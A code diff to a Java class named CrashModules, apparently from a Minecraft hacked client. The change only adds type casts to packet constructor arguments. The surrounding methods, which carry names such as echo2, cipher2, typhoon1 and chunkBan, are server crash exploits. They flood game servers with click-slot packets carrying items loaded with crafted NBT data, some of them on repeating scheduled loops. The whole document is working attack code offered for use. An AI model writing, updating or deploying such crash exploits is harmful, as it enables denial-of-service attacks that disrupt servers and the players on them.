@@ -57,7 +57,7 @@ public class CrashModules {
         ItemStack stack = new ItemStack(Items.CHERRY_CHEST_BOAT);
         stack.set(DataComponentTypes.CUSTOM_DATA, NbtComponent.of(comp));
         for (int i = 0; i < packets; i++)
-            PacketHelper.send(new ClickSlotC2SPacket(0, 0, 1, 1, SlotActionType.PICKUP, stack, Int2ObjectMaps.emptyMap()));
+            PacketHelper.send(new ClickSlotC2SPacket(0, 0, (short) 1, (byte) 1, SlotActionType.PICKUP, stack, Int2ObjectMaps.emptyMap()));
     }
 
     public static void echo2(int packets, int depth, int size, int sleep, long loops) {
@@ -74,7 +74,7 @@ public class CrashModules {
         ex.scheduleWithFixedDelay(() -> {
             if (check[0] >= loops || !PacketHelper.isConnected()) { ex.shutdown(); return; }
             for (int i = 0; i < packets; i++)
-                PacketHelper.send(new ClickSlotC2SPacket(0, 1, 10, 0, SlotActionType.PICKUP, stack, Int2ObjectMaps.emptyMap()));
+                PacketHelper.send(new ClickSlotC2SPacket(0, 1, (short) 10, (byte) 0, SlotActionType.PICKUP, stack, Int2ObjectMaps.emptyMap()));
             check[0]++;
         }, 0, sleep, TimeUnit.MILLISECONDS);
     }
@@ -97,7 +97,7 @@ public class CrashModules {
         ItemStack stack = new ItemStack(Items.KNOWLEDGE_BOOK);
         stack.set(DataComponentTypes.CUSTOM_DATA, NbtComponent.of(compoundTag));
         for (int i = 0; i < packets; i++)
-            PacketHelper.send(new ClickSlotC2SPacket(0, 0, 20, 0, SlotActionType.PICKUP_ALL, stack, Int2ObjectMaps.emptyMap()));
+            PacketHelper.send(new ClickSlotC2SPacket(0, 0, (short) 20, (byte) 0, SlotActionType.PICKUP_ALL, stack, Int2ObjectMaps.emptyMap()));
     }
 
     public static void strong1(int packets, int chars, int pages) {
@@ -137,7 +137,7 @@ public class CrashModules {
         ItemStack stack = new ItemStack(Items.CROSSBOW);
         stack.set(DataComponentTypes.CUSTOM_DATA, NbtComponent.of(stack2Tag));
         for (int i = 0; i < packets; i++)
-            PacketHelper.send(new ClickSlotC2SPacket(0, 0, 20, 0, SlotActionType.PICKUP_ALL, stack, Int2ObjectMaps.emptyMap()));
+            PacketHelper.send(new ClickSlotC2SPacket(0, 0, (short) 20, (byte) 0, SlotActionType.PICKUP_ALL, stack, Int2ObjectMaps.emptyMap()));
     }
 
     public static void cipher2(int packets, int size, int count, int sleep, long loops) {
@@ -158,7 +158,7 @@ public class CrashModules {
         ex.scheduleWithFixedDelay(() -> {
             if (check[0] >= loops || !PacketHelper.isConnected()) { ex.shutdown(); return; }
             for (int i = 0; i < packets; i++)
-                PacketHelper.send(new ClickSlotC2SPacket(0, 0, 37, 0, SlotActionType.PICKUP_ALL, stack, Int2ObjectMaps.emptyMap()));
+                PacketHelper.send(new ClickSlotC2SPacket(0, 0, (short) 37, (byte) 0, SlotActionType.PICKUP_ALL, stack, Int2ObjectMaps.emptyMap()));
             check[0]++;
         }, 0, sleep, TimeUnit.MILLISECONDS);
     }
@@ -186,7 +186,7 @@ public class CrashModules {
         ex.scheduleWithFixedDelay(() -> {
             if (check[0] >= loops || !PacketHelper.isConnected()) { ex.shutdown(); return; }
             for (int i = 0; i < packets; i++)
-                PacketHelper.send(new ClickSlotC2SPacket(0, 0, 37, 0, SlotActionType.PICKUP_ALL, stack, Int2ObjectMaps.emptyMap()));
+                PacketHelper.send(new ClickSlotC2SPacket(0, 0, (short) 37, (byte) 0, SlotActionType.PICKUP_ALL, stack, Int2ObjectMaps.emptyMap()));
             check[0]++;
         }, 0, sleep, TimeUnit.MILLISECONDS);
     }
@@ -207,7 +207,7 @@ public class CrashModules {
         ex.scheduleWithFixedDelay(() -> {
             if (check[0] >= loops || !PacketHelper.isConnected()) { ex.shutdown(); return; }
             for (int i = 0; i < packets; i++)
-                PacketHelper.send(new ClickSlotC2SPacket(0, 0, 37, 0, SlotActionType.PICKUP_ALL, stack, Int2ObjectMaps.emptyMap()));
+                PacketHelper.send(new ClickSlotC2SPacket(0, 0, (short) 37, (byte) 0, SlotActionType.PICKUP_ALL, stack, Int2ObjectMaps.emptyMap()));
             check[0]++;
         }, 0, sleep, TimeUnit.MILLISECONDS);
     }
@@ -235,7 +235,7 @@ public class CrashModules {
         ex.scheduleWithFixedDelay(() -> {
             if (check[0] >= loops || !PacketHelper.isConnected()) { ex.shutdown(); return; }
             for (int i = 0; i < packets; i++)
-                PacketHelper.send(new ClickSlotC2SPacket(0, 0, 37, 0, SlotActionType.PICKUP_ALL, stack, Int2ObjectMaps.emptyMap()));
+                PacketHelper.send(new ClickSlotC2SPacket(0, 0, (short) 37, (byte) 0, SlotActionType.PICKUP_ALL, stack, Int2ObjectMaps.emptyMap()));
             check[0]++;
         }, 0, sleep, TimeUnit.MILLISECONDS);
     }
@@ -249,7 +249,7 @@ public class CrashModules {
         ItemStack stack = new ItemStack(Items.PAINTING);
         stack.set(DataComponentTypes.CUSTOM_DATA, NbtComponent.of(tag));
         for (int i = 0; i < packets; i++)
-            PacketHelper.send(new ClickSlotC2SPacket(0, 0, 1, 1, SlotActionType.PICKUP, stack, Int2ObjectMaps.emptyMap()));
+            PacketHelper.send(new ClickSlotC2SPacket(0, 0, (short) 1, (byte) 1, SlotActionType.PICKUP, stack, Int2ObjectMaps.emptyMap()));
     }
 
     public static void typhoon1(int packets, int size, int count) {
@@ -261,7 +261,7 @@ public class CrashModules {
         ItemStack stack = new ItemStack(Items.STONE);
         stack.set(DataComponentTypes.CUSTOM_DATA, NbtComponent.of(root));
         for (int i = 0; i < packets; i++)
-            PacketHelper.send(new ClickSlotC2SPacket(0, 0, 20, 0, SlotActionType.PICKUP_ALL, stack, Int2ObjectMaps.emptyMap()));
+            PacketHelper.send(new ClickSlotC2SPacket(0, 0, (short) 20, (byte) 0, SlotActionType.PICKUP_ALL, stack, Int2ObjectMaps.emptyMap()));
     }
 
     public static void void1(int packets, int size) {
@@ -274,7 +274,7 @@ public class CrashModules {
         ItemStack stack = new ItemStack(Items.STRUCTURE_BLOCK);
         stack.set(DataComponentTypes.CUSTOM_DATA, NbtComponent.of(tag));
         for (int i = 0; i < packets; i++)
-            PacketHelper.send(new ClickSlotC2SPacket(0, 0, 1, 1, SlotActionType.PICKUP, stack, Int2ObjectMaps.emptyMap()));
+            PacketHelper.send(new ClickSlotC2SPacket(0, 0, (short) 1, (byte) 1, SlotActionType.PICKUP, stack, Int2ObjectMaps.emptyMap()));
     }
 
     public static void shock1(int packets, int size, int scales) {
@@ -295,7 +295,7 @@ public class CrashModules {
         ItemStack stack = new ItemStack(Items.CHEST);
         stack.set(DataComponentTypes.CUSTOM_DATA, NbtComponent.of(root));
         for (int i = 0; i < packets; i++)
-            PacketHelper.send(new ClickSlotC2SPacket(0, 0, 1, 1, SlotActionType.PICKUP, stack, Int2ObjectMaps.emptyMap()));
+            PacketHelper.send(new ClickSlotC2SPacket(0, 0, (short) 1, (byte) 1, SlotActionType.PICKUP, stack, Int2ObjectMaps.emptyMap()));
     }
 
     public static void test2(int packets) {
@@ -401,7 +401,7 @@ public class CrashModules {
         ItemStack book = new ItemStack(Items.WRITTEN_BOOK);
         book.set(DataComponentTypes.CUSTOM_DATA, NbtComponent.of(tag));
         for (int i = 0; i < packets; i++)
-            PacketHelper.send(new ClickSlotC2SPacket(0, 0, 20, 0, SlotActionType.PICKUP_ALL, book, Int2ObjectMaps.emptyMap()));
+            PacketHelper.send(new ClickSlotC2SPacket(0, 0, (short) 20, (byte) 0, SlotActionType.PICKUP_ALL, book, Int2ObjectMaps.emptyMap()));
     }
 
     public static void chunkBan(int x, int z, int packets) {
@@ -422,7 +422,7 @@ public class CrashModules {
         stack.set(DataComponentTypes.CUSTOM_DATA, NbtComponent.of(root));
         for (int i = 0; i < packets; i++) {
             PacketHelper.send(new ClickSlotC2SPacket(
-                0, 0, 20, 0, SlotActionType.PICKUP_ALL, stack, Int2ObjectMaps.emptyMap()));
+                0, 0, (short) 20, (byte) 0, SlotActionType.PICKUP_ALL, stack, Int2ObjectMaps.emptyMap()));
         }
     }
 
